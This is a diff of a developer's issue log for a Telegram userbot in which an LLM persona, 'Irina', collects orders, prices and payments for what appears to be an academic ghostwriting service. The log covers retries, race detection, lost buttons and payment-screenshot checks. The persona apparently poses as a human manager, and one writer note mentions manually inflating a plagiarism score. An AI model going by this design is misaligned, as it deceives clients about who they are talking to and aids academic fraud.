+after 2 retries, raising `openai.RateLimitError` unhandled from
+`ai_client.chat()`. That propagated out of `_process_message` entirely,
+caught only by `_debounced_process`'s outer `except Exception: logger.exception(...)`,
+which just logs and returns.
+
+Consequences, confirmed on the live run: the client (`Riley Sanchez`) sent
+"Ну так что, посчитали цену или нет?" and got **no reply at all** — not a bad
+reply, nothing. Worse, since `session["messages"].append(...)` happens early
+in `_process_message` but `_persist()` (which actually writes to
+`data/bot.db`) only runs at the very end, the crash meant the client's own
+message never made it into the bot's persisted conversation history either —
+confirmed by inspecting `data/bot.db` after the crash: the stored `messages`
+still ended at the pre-crash state, with no trace the message was ever
+received. Any tool-call progress already made earlier in that same turn's
+loop iterations (before the call that hit the 429) was discarded the same
+way, since it only lived in the local `session`/`working_messages` objects
+that got abandoned when the exception unwound the call stack.
+
+**Applied:**
+- `bot/ai_client.get_client()` now passes `max_retries=0` to the `OpenAI`
+  client — stops the SDK's own sub-second retries from wasting attempts
+  against a per-minute limit and muddying the retry accounting below.
+- `bot/agent.py` adds `_chat_with_rate_limit_retry()`: on `RateLimitError`,
+  waits `_RATE_LIMIT_BACKOFF_SECONDS=20` via `await asyncio.sleep(...)`
+  (non-blocking — a synchronous `time.sleep` here would freeze Telethon's
+  event loop for the whole persona process, risking the disconnects in #17)
+  and retries, with a shared budget of `_RATE_LIMIT_MAX_RETRIES=2` for the
+  **entire turn** (not per loop iteration — capping it per-iteration could
+  chain into a multi-minute worst case across `MAX_TOOL_ITERATIONS=5`
+  iterations if the account stays rate-limited).
+- The tool-calling loop in `_process_message` now wraps the model call in
+  `try/except`: if it still fails after retries (rate limit exhausted, or any
+  other API/network error), the loop breaks with a graceful holding reply
+  ("Секунду, у меня сейчас небольшая техническая заминка — вернусь с ответом
+  через пару минут.") instead of letting the exception propagate — the client
+  always gets *something*, and `_persist()` still runs afterward so the
+  turn's history isn't silently dropped the way it was here.
+
+**Verified:** restarted `run_irina.py` with the fix and re-sent a follow-up
+message in the same live chat — no more unhandled crash, and (per #16's
+verification above) the turn completed normally through real tool calls to a
+real quoted price.
+
+**Not fixed / out of scope:** the account's 3 RPM cap itself. This is
+almost certainly a Moonshot free/trial-tier limit, not something fixable in
+this codebase — worth checking the Moonshot dashboard for the account's
+actual plan/quota before relying on this bot for real traffic, since even
+with the retry/backoff above, a single normal order-collection turn can
+still take 20-60+ seconds longer than expected if it collides with the cap.
+
+## 20. Possible cross-process lost update on the session row — OPEN, instrumented, verify after deployment
+
+Found in the pre-deploy design review by reading the code; **not reproduced on
+real traffic**. `db.save_session` rewrites the whole `sessions` row from a snapshot
+read at the start of a model turn (`agent._persist`), a scheduler tick
+(`scheduler._persist`) or a control-bot handler (`control_bot._save`). A model turn
+can run for tens of seconds, and a control-bot loop such as `_broadcast_new_orders`
+reads a session, awaits Telegram sends to every subscriber, and only then saves. If
+another process (or another handler) changes the same row in between — a `/claim`
+or "Взять заказ" press, an admin approval, a pause — the later write puts the stale
+values back: `claimed_by` back to NULL, `deliverable_approved` back to False, a
+cleared `paused`. The in-process chat lock (`agent._chat_locks`) does not cover the
+other process, and `db.claim_order` is atomic only for the claim itself.
+
+**Decision:** deploy as is, measure on real traffic, fix only if it shows up.
+
+**Instrumentation applied (detection only, no behavior change):**
+- Three new session columns (`bot/db.py`): `row_version`, `row_written_by`,
+  `row_written_at`. `save_session` and `claim_order` bump the version on every write
+  and stamp who wrote it (`run_irina.py:<pid>` etc.). Existing databases get the
+  columns automatically on first start.
+- Every session dict carries the `row_version` it was read with. `save_session`
+  checks it against the DB inside a `BEGIN IMMEDIATE` transaction; if it differs, the
+  row was changed in the meantime and the save is about to overwrite that change.
+  That is logged **after** the commit (never while holding the write lock) as a
+  `LOST_UPDATE_SUSPECTED` warning and as one JSON line in `data/lost_updates.jsonl`:
+  persona, chat, order, loaded vs DB version, who wrote the overwritten version and
+  when, who is overwriting it, and every column whose DB value differs from what is
+  being written. A logging failure never blocks the save.
+- Tests: `tests/test_lost_update_log.py`. A synthetic check (two real processes,
+  tight loops, 600 saves) kept the version counter exact (601/601), raised no
+  `database is locked`, and flagged 228 overlapping writes — it proves the detector
+  works and the race is mechanically real, and says nothing about how often it
+  happens in production.
+
+**How to read an entry:** `changed` lists every column that differs, including ones
+the saving process changed on purpose. The columns that matter are those the
+overwriting process had no reason to touch — e.g. `claimed_by: ["42", "None"]` on a
+persona's save, or `deliverable_approved` / `paused` flipped back. Look at
+`overwritten_writer` (the process whose write was lost) and `this_writer`.
+Checking commands are in `deploy/DEPLOY.md`, "After deployment".
+
+**If real clobbers show up:** switch the writers from whole-row to field-level
+updates (only the columns the turn actually changed, via the snapshot diff), or
+retry the turn on version mismatch. Not worth building before there's evidence.
+
+## 21. Chat model skips `update_order` on single-field turns — order data never saved — FIXED (code-side capture), not yet deployed
+
+Found on the first real test chat after switching Irina to `qwen/qwen3.7-plus`
+(2026-11-18, a test chat on Irina). Over the first 11 client messages the model never
+called `update_order` (all 11 chat calls ended `finish_reason=stop`, `collected` stayed
+`{}`), although its replies said "тема зафиксирована" / "срок зафиксирован". Everything
+was saved in one batch only after the last question was answered. The order therefore
+looked "not created" to the people testing: no fields, no price, nothing for the
+dashboard. Replaying the same client messages on the server (throwaway DB) gave 2 and 4
+tool calls over 12 turns, so it is the model, not that one chat. Why the old guard missed
+it: `_ACTION_NARRATION_RE` deliberately ignores replies that end in a question, and while
+collecting data nearly every reply is a question; the `model_ab.py` scenarios hand over
+explicit fields per message, so they never exercised it.
+
+**Fix (bot/agent.py):** while the order is in `collecting`, a separate short model call runs
+BEFORE the reply (`_capture_fields`: only the `update_order` tool, `tool_choice="required"`,
+last 6 messages) and the code writes what the client stated into `collected`. The chat
+model then sees an accurate state block. If the call fails (API error, rate limit,
+provider rejects `tool_choice`) the turn proceeds as before. Kill switch:
+`FIELD_EXTRACTION=off` in `.env` + restart. Value checks (`_value_problem`) apply to this
+path and to the chat model's own `update_order`: "да"/"ок"/"нет" is never a work type,
+topic or originality; a negation never becomes `referral` (a non-empty referral gives a
+discount); a deadline in the past is rejected; volume must be a sane integer. Rejected
+fields come back to the model as `not_saved` + a note. `price_pending` / `calculate_price`
+logic (#16) is unchanged. `MAX_TOOL_ITERATIONS` raised 5 → 7 (see below).
+
+**Found while verifying, fixed in the same change:**
+- First version of the extractor wrote `originality="да"` in 2 of 3 replays: the client's
+  "да" confirmed the deadline, but the manager's message also asked about originality, and
+  the fourth required field became "known", so the price was calculated early. Fixed in the
+  prompt (a "да" confirms only a yes/no question) and by the code check above; 0 of 5
+  replays afterwards.
+- With all four fields already recorded before the first model call, the quote turn needs
+  forced `update_order` → `calculate_price` → `save_order` → reply, and the live model
+  often adds repeats (up to 5 tool calls + the reply). At the old limit of 5 the client got
+  the stall text "Секунду, уточню детали и вернусь с ответом." instead of the price in 8 of
+  20 runs of scenario 13; at 7, 8 of 8 runs ended with the price. Mechanical, not just
+  statistical: a 5-tool chain plus the reply is 6 model calls.
+
+**Verification (real model, throwaway DB, server copy of the code):** new `model_ab.py`
+scenarios 13 ("one field per message") and 14 ("client doesn't know what originality
+is"): 1/6 pass with capture off (`--no-capture`; reproduces the live failure: fields
+missing), 4/6 with capture on before the iteration fix, scenario 13 at 7 iterations 8/8.
+Scenario 1 (explicit fields) 4/4. Unit tests: `tests/test_field_capture.py`.
+
+**Not covered / left as is:**
+- When the client says "не знаю" about originality the extractor records nothing (by
+  design), but the chat model sometimes settles on a "standard" value itself and quotes it
+  (old behavior, seen in replays: "70%", "75%"). Whether a default is acceptable is a
+  business call.
+- `price_pending` only checks the four required fields, so as soon as the client names the
+  originality the price is quoted — before methodics / wishes / referral are asked (the
+  prompt says to wait for wishes). Capture makes this reachable on every order. A referral
+  named after the quote is not captured (capture runs only in `collecting`), so the
+  discount would depend on the chat model calling `update_order` itself.
+- Not tested on Kimi (the extra call counts against its 3 RPM cap; use `FIELD_EXTRACTION=off`
+  there). Cost of the extra call is roughly $0.0004–0.0006 per collecting turn on Qwen;
+  watch `purpose=extract` and the `field_capture` guard event in `scripts/usage_report.py`
+  (`field_capture` = the chat model skipped `update_order` and the code had to save the field).
+
+## 22. Inline buttons are silently dropped on every message that carries files — FIXED, not yet deployed
+
+Found 2026-11-26 in a review of the work-submission / review / revision flow;
+**confirmed against real Telethon 1.45** (scratch script that captures the outgoing
+request): `client.send_file(to, [path], caption=..., buttons=...)` with a *list* —
+even a list of one file — goes through `_send_album` and sends a
+`SendMultiMediaRequest`, which has no `reply_markup` field. `buttons=` is ignored
+without an error. With a single path (not a list) the buttons are kept.
+
+The bot always passes a list, so these messages arrive without buttons:
+- deliverable review card to admins (`_send_deliverable_review`,
+  `bot/control_bot.py:1077`) — always has files, so the pushed card **never** shows
+  «✅ Одобрить / ❌ На доработку / 📝 Заменить файл»;
+- reply-to-corrections review card (`_send_reply_review`, `:1117`);
+- new-order broadcast when the client sent files (`_broadcast_new_orders`, `:817`) —
+  «✅ Взять заказ» missing;
+- correction notice to the writer (`_notify_corrections`, `:843`) — «📤 Ответить на
+  правки» missing; nearly every order has client files, so this is the usual case;
+- payment review card, push and `/payments` (`:1039`, `:1872` via
+  `event.respond(file=files, buttons=...)`).
+
+Not fully blocking — the same actions are reachable through `/start` → menu and
+`/myorders` — but the push cards look broken and staff have to know the workaround.
+The offline tests miss it because the fake clients accept `buttons` on `send_file`.
+
+**Fix:** send the files first (album, caption optional), then a separate
+`send_message` with the card text and buttons. Add a test that fails if any
+`send_file` call is given both a list and `buttons`.
+
+**Applied (2026-11-26):** new `control_bot._send_card(client, to, text, buttons, files,
+files_caption)`: files go first as one `send_file` with a short caption ("Сданная работа по
+заказу …") and no buttons, then the card itself as a plain `send_message` with the buttons,
+so the buttons are always present and sit at the bottom. If the files fail to send, the card
+still goes out, with a "⚠️ Файлы … отправить не удалось" line. All six call sites use it:
+`_broadcast_new_orders`, `_notify_corrections`, `_notify_payment_reviews`, `/payments`,
+`_send_deliverable_review`, `_send_reply_review`. Side effect: the card text is no longer a
+caption, so it gets the 4096-char message limit instead of 1024 — this removes the
+review-card part of #26 (the client-facing captions in `scheduler.py` are unchanged).
+The approve/reject/claim callbacks `event.edit` the message the button is on, which is now
+the text card — works the same.
+
+Tests: `tests/test_card_buttons.py` — a strict fake client that raises, like real Telethon
+drops, when `send_file` gets a list plus `buttons`; checks each card keeps its buttons with
+one and several files, the file-failure path, and an AST check that no call in `bot/` passes
+files and `buttons` in one request. Not checked against live Telegram yet.
+
+## 23. Writer's comment "to the admin" is sent to the client verbatim — FIXED, not yet deployed
+
+The submit button's prompt (`_submit_draft_view`, `bot/control_bot.py:657`) tells the
+writer «Комментарий администратору — текстом или подписью к файлу». That text is
+stored as `deliverable_note`, and `scheduler.check_deliveries` (remaining = 0) and
+`check_final_release` use it as the **caption of the files sent to the client**
+(`bot/scheduler.py:116`, `:167`). The admin review card labels it «Комментарий
+исполнителя» and nothing says it will go to the client. An internal remark
+("антиплагиат 62%, дотянул вручную") reaches the client. Same for `/deliver <id> <text>`.
+
+Also: `_apply_reject_deliverable` does not clear `deliverable_note`, and
+`_submit_confirm` falls back to `order["deliverable_note"]`, so a stale note from a
+rejected submission is reused on resubmission.
+
+The revision reply text (`worker_reply_text`) is also relayed to the client as-is
+(`check_correction_replies`); that is closer to intended, but neither the writer's
+prompt nor the admin card says so.
+
+**Fix:** split "note to admin" from "message to client" (or always send
+`DEFAULT_COMPLETION_TEXT` / an admin-editable text to the client), clear the note on
+reject, and label on the review card exactly what the client will receive.
+
+**Applied (2026-11-26):** the writer's comment is internal only.
+- `scheduler.check_deliveries` (nothing left to pay) and `check_final_release` always send
+  `DEFAULT_COMPLETION_TEXT` as the caption; `deliverable_note` is never sent to the client
+  and never written into the chat history.
+- `_apply_reject_deliverable` clears `deliverable_note`; `_submit_confirm` no longer falls
+  back to the order's old note. (`/deliver` without text still keeps the note of a
+  submission that is *still pending*, so appending a file does not wipe it.)
+- Writer prompt (`_submit_draft_view`): the work comment "видит только команда, клиенту он не
+  отправляется"; the revision-reply prompt warns the text goes to the client as is.
+- Review cards: the deliverable card labels the comment "только для команды, клиенту не
+  уходит" and shows the exact text the client will get; the reply card says "Клиент получит
+  этот текст как есть" (or the standard `DEFAULT_REVISION_REPLY_TEXT` if the writer wrote none).
+- Admin «📝 Заменить файл» for a deliverable: the caption no longer overwrites the note (it
+  used to become the client text); for a revision reply the caption still becomes the
+  client-facing text, and the prompt says so.
+
+Not done: no admin-editable client text per order — the client always gets the standard
+message. Tests: `tests/test_client_facing_text.py`. Not checked against live Telegram.
+
+## 24. Second-round remarks are lost while a revision reply is under review — FIXED 2026-11-26 (offline tests, not deployed)
+
+`agent._tool_request_correction` accepts `revision_in_progress`, so the client can
+send new remarks while the writer's reply is waiting for admin review
+(`worker_replied_at` set). Then:
+- `correction_text` is **overwritten**, not appended — the first round's text is gone;
+- status → `revision_requested`; `_notify_corrections` sends the new remarks to the
+  writer and sets `revision_in_progress`, but `_submit_button` hides the reply button
+  (reply already pending) and a tap says «Ответ на правки уже отправлен…»;
+- the admin approves the *old* reply (`_apply_approve_reply` checks no status), and
+  `scheduler.check_correction_replies` relays it and sets `status = "completed"`
+  unconditionally (`bot/scheduler.py:209`). The new remarks are now orphaned: the
+  writer cannot answer them (order completed) and nobody is told.
+- If the scheduler tick runs before `_notify_corrections`, the order is already
+  `completed` and `list_pending_corrections` (needs `revision_requested`) never
+  notifies the writer at all.
+
+**Fix:** when relaying a reply, only complete the order if no newer correction
+arrived after `worker_replied_at` (otherwise go back to `revision_in_progress` and
+re-notify); append to `correction_text` instead of replacing; or refuse /
+escalate new remarks while a reply is under review.
+
+**Fixed (2026-11-26):**
+- `agent._tool_request_correction` now also accepts `revision_requested`. While a round is
+  open (`revision_requested` / `revision_in_progress`) new remarks are **appended** to
+  `correction_text` under «➕ Клиент дописал (<time>)»; the urgent flag is OR-ed, never
+  dropped. After `completed` a new round still replaces the text. The status prompts for
+  both revision states tell the model to call `request_correction` with only the *new*
+  remark.
+- `scheduler.check_correction_replies`: if `correction_requested_at >= worker_replied_at`
+  (remarks came after the reply being relayed), the reply is still sent, but the order
+  goes back to `revision_requested` with `correction_notified = False` instead of
+  `completed`. `_notify_corrections` then sends the writer the remarks with a working
+  reply button. This also covers the scheduler-before-bot race.
+- `_notify_corrections`: when a reply is still under review, the writer gets the added
+  remarks with no button and a note to wait; the button card follows after the relay.
+- `_format_order` (review card / dashboards): the "reply under review" line now also
+  shows in `revision_requested`, plus «➕ Клиент дописал правки после этого ответа…».
+
+Not done: the cumulative `correction_text` still shows the already-answered first
+round to the writer on the second notice (it is marked by the «➕» header). A rejected
+reply works as before: the writer re-answers everything. Tests:
+`tests/test_second_round_remarks.py`. Not checked against live Telegram or the live model.
+
+## 25. Removed writer keeps their orders and still receives client remarks and files — FIXED 2026-11-26 (offline tests, not deployed)
+
+`/remove_writer` (`bot/control_bot.py:1693`) only deletes the staff row. Orders
+claimed by that person keep `claimed_by`, and there is no command to unclaim or
+reassign an order, so they are stuck. `_notify_corrections` does not check
+`_is_authorized(claimed_by)`: the ex-writer keeps getting the client's correction
+text plus every client file of the order (privacy leak), and the reply button
+answers «Нет доступа». A failed correction notice (`continue` without marking) is also
+retried every tick forever with no admin alert. Related: #4.
+
+**Fix:** add `/reassign <order> <writer>` (and/or unclaim back to the free pool);
+on `/remove_writer`, list their open orders to the admin; skip and alert admins
+instead of notifying an unauthorized claimant.
+
+**Fixed (2026-11-26):**
+- New helper `control_bot._claimant(session)`: `claimed_by` only if that person is still
+  staff (`_is_authorized`). All notices that go to the claimant use it: corrections,
+  payment pause/resume, escalation pause/resume, rejected work/reply, replaced file,
+  deadline reminders. For an orphaned order the deadline reminder goes to admins instead.
+- `_notify_corrections`: if the claimant is no longer staff, nothing is sent to them (no
+  remarks, no client files). Admins get one alert (`orphan_alerted`) with the
+  `/reassign` hint. The remarks stay queued and go to the new writer after `/reassign`.
+- Send failures: `correction_notify_failures` counts them. On the 3rd failure in a row
+  admins get an alert. Retries go on. The counter resets on success and on reassign.
+- New admin commands `/reassign <order> <@username|id|me>` and `/unclaim <order>`
+  (`_apply_reassign`). Allowed for `in_progress` / `revision_requested` /
+  `revision_in_progress`. The target must be current staff. `/unclaim` only for
+  `in_progress` with nothing submitted: it clears `claimed_by` and `broadcast_sent`, so
+  the order is re-broadcast with «Взять». On reassign: the old writer's submit draft is
+  discarded; an unanswered revision goes back to `revision_requested` so the new writer
+  gets the remarks with a reply button; a reply or work already under review is kept.
+  The new writer gets the order card, the old one (if still staff) a short notice,
+  the other admins a "X → Y" line.
+- `/remove_writer` now lists the person's open orders with the `/reassign` hint and a
+  «↩️ → в свободные» button (`unclaim:` callback) for the in-progress ones.
+- The admin order card shows «⚠️ Исполнитель больше не в команде…» for orphaned orders.
+
+Not done: if work or a reply submitted by the old writer is rejected after a reassign,
+the rejection (with the re-submit button) goes to the new writer. No `/reassign` for
+`awaiting_final_payment` / `completed` (nothing to hand over; later remarks on such an
+order trigger the orphan alert). Tests: `tests/test_reassign_writer.py`. Not checked
+against live Telegram.
+
+## 26. Client-facing send failures are swallowed; long captions break sends — FIXED 2026-11-26 (offline tests, not deployed)
+
+- `check_deliveries`, nothing left to pay: if `send_file` fails, the order is still
+  set to `completed` and persisted (`bot/scheduler.py:112-127`). The client never gets
+  the work; only a log line.
+- `check_deliveries`, final payment: if sending the requisites fails, the status still
+  moves to `awaiting_final_payment`; the client never saw the requisites, and 20 h
+  later `check_silence` asks whether they managed to pay.
+- Telegram caption limit (1024 chars for the control **bot**; user accounts 1024, or
+  4096 with Premium). Telethon does not truncate. The admin review cards are
+  `_format_order` (free-text topic / wishes / methodics) + note as the caption — easily
+  over the limit; the send fails, but `deliverable_review_notified` /
+  `worker_reply_review_notified` are set anyway, so admins never get the push. A long
+  `deliverable_note` / `worker_reply_text` makes `check_final_release` /
+  `check_correction_replies` fail and retry every minute forever, with no alert.
+
+**Fix:** keep status unchanged on send failure (retry next tick) and alert admins after
+N failures; send long text as a separate message instead of a caption (this also
+falls out of the #22 fix); only set `*_notified` when at least one admin got the card.
+
+**Fixed (2026-11-26):**
+- Scheduler (`check_deliveries` both branches, `check_final_release`,
+  `check_correction_replies`): on a send failure the status and the order fields stay as
+  they were and the tick `continue`s, so the next tick retries. For the final payment this
+  means the order stays `in_progress` (and keeps `payment_proof_paths`) until the
+  requisites actually go out. The "nothing left to pay" path now also writes the
+  completion text into the chat history, like `check_final_release`.
+- New order fields `client_send_failures` / `client_send_failure_info` /
+  `client_send_alerted` (`scheduler._send_failed` / `_send_succeeded`). The persona account
+  cannot write to admins, so the control bot's new `_notify_client_send_failures` sends one
+  alert per failure streak after `CLIENT_SEND_ALERT_AFTER` (3) failures in a row, with what
+  failed and the error. It re-reads the row before setting the flag. Retries go on; the
+  counter resets on success and on `start_new_order`.
+- Length: new `bot/tg_limits.py`. `send_files_with_text` uses the caption only when the
+  text fits 1024 UTF-16 units; otherwise it sends the files without a caption and then the
+  text as a message. `send_long_message` splits text over 4096 into several messages, with
+  the buttons on the last one. `_send_card` uses it too, so a review card with long free-text
+  fields no longer fails.
+- `_notify_pending_deliveries`, `_notify_pending_replies` and `_notify_payment_reviews` set
+  their `*_notified` flag only if at least one admin got the card; otherwise they retry next
+  tick. `_send_deliverable_review` / `_send_reply_review` now return the number of admins
+  reached.
+
+Not done: if the files go out but the separate long text fails, the next tick resends the
+files too (a duplicate is better than a missing reply). Admins get no "recovered" notice
+when a send succeeds after an alert. `check_silence` and the payment pause/resume notices
+still only log and retry, with no counter. Tests: `tests/test_client_send_failures.py`.
+Not checked against live Telegram.
+
+## 27. Admin «📝 Заменить файл» collapses the submission to one file; albums produce N cards — OPEN
+
+The replace flow (`_catch_pending_admin_input`, `bot/control_bot.py:1734-1790`) sets
+`deliverable_paths = [saved_path]` (same for `worker_reply_paths`), so replacing one
+file of a multi-file submission (work + plagiarism report) drops the others. It also
+does not skip `grouped_id`: an album sent as the replacement is handled message by
+message — each one overwrites the previous and re-sends a fresh review card to every
+admin, leaving only the last file.
+
+**Fix:** handle albums in the replace flow (like the submit draft does), and offer
+"replace all" vs "add file", or let the admin pick which file to replace.
+
+## 28. Minor gaps in the work / revision flow — FIXED
+
+- Rejected deliverable / reply files are dropped from the order but stay on disk in
+  `data/deliverables/…` (only cancelled *drafts* are deleted).
+- `/active` (`db.list_active_orders`) lists only `in_progress`; admins have no
+  dashboard of orders in `revision_requested` / `revision_in_progress`.
+- No deadline or reminder for unanswered remarks: `_notify_deadline_reminders` covers
+  `in_progress` only.
+
+**Fix:**
+- `_apply_reject_deliverable` / `_apply_reject_reply` delete the rejected files via
+  `_discard_draft_files` (only inside `DELIVERABLES_DIR`). The «Заменить файл» flow
+  also deletes the files it replaced.
+- `db.list_active_orders` now includes `revision_requested` / `revision_in_progress`,
+  so `/active` and «🗂 Все в работе» show them (the card shows the status). The admin
+  dashboard's "nearest deadlines" still counts only `in_progress`, because a revision
+  order's original deadline has passed and would just read "просрочен".
+- New `control_bot._notify_unanswered_corrections` runs on every tick. For
+  `revision_in_progress` with no writer reply yet, it counts from `correction_requested_at`:
+  at 24 h it reminds the writer (with a «📤 Ответить на правки» button), and at 48 h it
+  reminds the writer and the admins. Urgent remarks use 3 h / 8 h. If the writer was
+  removed, it alerts admins only. New columns `correction_reminder_stage` /
+  `correction_reminder_for`: the stage applies only to the round with that timestamp,
+  so a client's added remarks restart the count without an explicit reset.
+- Tests: `tests/test_revision_flow_gaps.py`.
+
+## 29. Admin cannot set a custom client message for a delivered order — FIXED 2026-11-27 (offline tests, not deployed)
+
+Follow-up to #23. Since the #23 fix the client always receives `DEFAULT_COMPLETION_TEXT`
+with the finished work (`scheduler.check_deliveries` when nothing is left to pay,
+`scheduler.check_final_release` after the final payment). That was the safe choice,
+because the writer's comment is internal. But there is now no way to say anything
+order-specific to the client with the files, for example "the plagiarism report is in
+the second file", "the appendix with tables is a separate .xlsx", or "formatted per
+your university's methodics as you asked". Before #23 the admin could do this, by
+accident, through the «📝 Заменить файл» caption. The only option left is to pause the
+chat and write by hand from the persona account, which is clumsy and races the scheduler.
+
+The final-payment message has the same gap: `check_deliveries` sends the fixed
+"Работа готова! Для получения файлов нужно доплатить …" text with no room for a note.
+
+**Proposal:**
+- New order field `client_delivery_text` (TEXT, default `NULL`, in `db.py`'s column map).
+  `NULL` means the standard text. Keep it separate from `deliverable_note`, so a
+  writer's internal remark can never end up there.
+- New button «✏️ Текст клиенту» on the deliverable review card
+  (`_deliverable_review_card`), admins only. It works like reject/replace: it sets
+  `pending_admin_input` kind `client_delivery_text`, and the admin's next message
+  becomes the text. A «↩️ Стандартный» option resets it to `NULL`.
+- The card already shows "📨 Клиент получит файлы с текстом: «…»". Make it show
+  `client_delivery_text` when it is set, so the admin approves exactly what will go out.
+- Changing the text after approval: either reset `deliverable_approved` (the admin
+  re-approves the new text) or allow edits only before approval. Pick one and state it
+  on the card.
+- Scheduler: `client_delivery_text or DEFAULT_COMPLETION_TEXT` in both delivery paths.
+  Clear the field on reject (`_apply_reject_deliverable`) and when a new order starts in
+  the same chat (`agent.py` reset block, next to `deliverable_note`).
+- Length: send the text as a separate message after the files, not as a caption. That
+  avoids the 1024-char caption limit (#26). Alternatively, cap the input at 1024 and
+  say so.
+- Writers must not be able to set it. Only admins see the button, and the callback
+  checks `_role_for(...) == "admin"`.
+
+**Open questions (business):**
+- Should the admin text replace the standard text or be added to it? The standard text
+  carries the referral-discount line, so adding probably works better.
+- Should the same option exist for the final-payment requisites message, and for
+  revision replies (today the writer's text goes out as is, and admins can only reject
+  or replace it)?
+
+**Tests:** the field round-trips through the db; the scheduler uses it when set and the
+default when `NULL`; reject and new-order reset clear it; a writer pressing the button
+gets «Нет доступа»; the card shows the custom text.
+
+**Fixed (2026-11-27):**
+- New column `client_delivery_text` (TEXT, NULL means standard only). It is separate from
+  `deliverable_note`.
+- Decision: the admin text is **added before** the standard text (`scheduler.completion_text`:
+  `custom + "
+
+" + DEFAULT_COMPLETION_TEXT`), so the referral line stays. Used in both
+  `check_deliveries` (nothing left to pay) and `check_final_release`. Long text already goes
+  as a separate message after the files (#26 `send_files_with_text`). Input is capped at
+  `CLIENT_DELIVERY_TEXT_LIMIT` (3000).
+- Decision: the text can be changed **only before approval**. The review card has
+  «✏️ Текст клиенту» (`cdt:set:`) and, when a text is set, «↩️ Стандартный текст»
+  (`cdt:reset:`). Both are admin-only. The next admin message becomes the text (pending kind
+  `client_delivery_text`); a command cancels. Each change re-sends the card to all admins.
+  The card shows the exact combined text and says that edits are allowed only before approval.
+- Cleared on reject (`_apply_reject_deliverable`) and on a new order (`agent` reset block).
+- Tests: `tests/test_client_delivery_text.py`.
+
+Not done: the final-payment requisites message and revision replies still have no admin
+text (the open business question). An admin who approves from an *older* card, sent
+before another admin changed the text, approves the new text without having seen it. The
+fresh card goes to everyone, but the old card's buttons still work. Not checked against
+live Telegram.
+
+## Live test 2026-11-18/19 (Irina, production droplet) — findings
+
+First end-to-end test chat on the droplet, on the code deployed 2026-11-18 (before the
+2026-11-27 deploy), model `qwen/qwen3.7-plus`, reasoning off. The chat ran from
+2026-11-18 22:22 to 2026-11-19 15:11 MSK: diploma, deadline about three weeks out, five files, a referral, price
+31000 (32000 − 1000 referral), prepayment 15500, then a «payment screenshot», a status
+question and a request to see a draft. Total cost $0.029 over 24 model calls (avg 2.4 s).
+Price, discount, prepayment amount and requisites were all correct; no tool errors, no
+code guard fired.
+
+What this test showed for existing entries:
+- **#21 confirmed live**: no `update_order` on any single-field turn; everything was
+  written in one call after the referral answer. Fix is in the 2026-11-27 deploy.
+- **#26 (payment review part) confirmed live**: `_notify_payment_reviews` failed for both
+  admins with `MediaCaptionTooLongError` (card text as album caption), and the old code
+  set `payment_claim_notified=1` anyway — neither admin ever saw this payment claim. Fix
+  (#22 `_send_card` + "notified only if delivered") is in the 2026-11-27 deploy; not yet
+  re-checked on live Telegram.
+
+New issues from this test: #30–#35.
+
+## 30. A screenshot the vision check rejects still moves the order to `in_progress` — FIXED (2026-11-29, not deployed)
+
+The client sent a QR code for a Chinese merchant instead of a bank receipt. The vision
+check got it right: `{"amount_seen": null, "recipient_seen": "<merchant name>", "looks_valid":
+false, "note": "Это не скриншот банковского перевода, а изображение QR-кода…"}`. But
+`_tool_confirm_payment_sent` (`bot/agent.py:1206`) only appends that verdict to
+`payment_claim_note` for the admin card; the status goes to `in_progress` regardless, and
+Irina told the client «Заказ принят в работу, передала исполнителю все материалы». The
+order was broadcast and claimed by a writer at 22:48, i.e. work started on a fake payment.
+Combined with the #26 notification failure, nobody was alerted at all.
+
+This is the documented design (advance on the client's word, admins verify by bank — README
+«Реквизиты для оплаты»), but `looks_valid: false` with no amount seen is a much stronger
+signal than "unverified".
+
+**Proposal (needs a business decision):** when vision returns `looks_valid=false` (or
+`amount_seen` is null / differs from the expected amount), do not advance. Keep
+`awaiting_prepayment`, have the bot ask once for a proper receipt (amount and recipient
+visible), and send the admin card marked «⚠️ Скриншот не похож на перевод». Alternatives:
+advance but hold the new-order broadcast until an admin confirms; or advance as now but
+make the admin card urgent. Same logic for `awaiting_final_payment` (there it gates the
+file release, so it matters more). If the vision call itself fails, keep today's
+behaviour.
+
+**Fixed (2026-11-29):**
+- Decision: **hold and ask once**. `agent._suspicious_receipt_reason` flags the vision
+  result when `looks_valid` is false, `amount_seen` is missing, or it differs from the
+  expected amount (prepayment, or price − prepaid for the final payment) by 1 ₽ or more.
+- First flagged claim: `confirm_payment_sent` returns an error and the status does not
+  change. The model is told to ask for a receipt that shows the amount and recipient, and not
+  to say the work has started. New column `payment_receipt_rerequested` is set, and a
+  `payment_receipt_hold` warning is logged.
+- Next claim (whether the screenshot is still bad or there is none): the order advances
+  as before, and `payment_claim_note` starts with «⚠️ Скриншот не похож на перевод (reason;
+  клиента уже просили прислать чек)», so the admin card shows it. A good receipt advances
+  with no mark.
+- No screenshot, missing requisites, or a vision error: same as before (advance on the
+  client's word).
+- The flag is cleared when the order advances, when a new payment window opens
+  (`request_prepayment`, final-payment requisites in `scheduler`) and on `start_new_order`.
+- Tests: `tests/test_payment_receipt_hold.py`.
+
+Not done: admins get no alert during the hold (they see the claim only once it goes
+through). Once the second claim goes through on a final payment, files are still released
+on the next scheduler tick unless an admin uses `/pause_payment`. A wrong amount reading
+by the vision model costs the client one extra round. Not checked against the live model
+or live Telegram.
+
+## 31. Irina answers Telegram's service account (777000) as a client — OPEN
+
+`userbot.py:41` handles every incoming private message (`e.is_private`), so service
+notifications from Telegram (user id 777000) go through `agent.handle_message`. On
+2026-11-18 22:38 a «Незавершенная попытка входа» notice got a full greeting and «Похоже,
+Вы случайно отправили мне системное уведомление…», created a `sessions` row in
+`collecting` and cost a model call. Login codes arrive the same way, so the text of a
+login code is sent to the LLM provider.
+
+**Fix:** ignore 777000 (and bots: `sender.bot`) in the handler before calling the agent;
+optionally forward service notices to admins via the control bot instead, since they can
+be security alerts. Delete the stray `irina/777000` session row on the server.
+
+Side note: that notice reported a sign-in attempt from an unknown device at
+19:32:40 UTC on 2026-11-18, correct code but wrong 2FA password. If no one on the team
+was logging in then, check Irina's active sessions.
+
+## 32. The chat model says it chose a "standard" originality when the client doesn't know — OPEN
+
+Client: «не знаю наверное не проверяют». Irina: «Хорошо, поставлю стандартный уровень
+оригинальности», then later «Стандартный уровень — 70-80%, подойдёт?» (the client never
+answered that, the value was recorded from the files turn). Since #21 the extractor
+refuses to *record* an unconfirmed default (`agent.py:1659`), but nothing stops the chat
+model from *telling* the client it picked one, which is a commitment made on the
+client's behalf. Already listed as a #21 leftover; no fix yet.
+
+**Fix:** a rule in the collecting-stage prompt: when the client doesn't know, explain
